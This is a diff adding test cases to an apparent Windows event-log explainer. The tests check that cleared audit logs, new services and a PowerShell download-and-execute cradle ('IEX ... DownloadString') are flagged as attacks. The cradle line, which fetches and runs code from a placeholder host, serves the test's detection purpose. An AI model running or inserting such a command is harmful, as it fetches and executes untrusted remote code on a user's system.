@@ -371,6 +371,9 @@ def test_windows_log_and_what_it_means():
     text = head + '"1700000000000","2","Microsoft-Windows-Eventlog","1102","Security","The audit log was cleared"\n"1700000000000","4","Service Control Manager","7045","System","A service ""x"" was installed"\n"x","","","","",""\n'
     e = eventlog.parse_csv(text)
     assert [eventlog.explain(x).key for x in e] == ["log_gone", "service_new"] and all(eventlog.explain(x).attack for x in e)
+    script = [eventlog.Event(1, 3, "Microsoft-Windows-PowerShell", t, 4104) for t in ("function Get-Volume { }", "IEX (New-Object Net.WebClient).DownloadString('http://x')")]
+    assert [eventlog.explain(x).attack for x in script] == [False, True]
+    assert eventlog.parse_csv(head + '"' + "a" * 200_000) == []
     assert eventlog.parse_csv("") == [] == eventlog.parse_csv("nonsense")
 
 
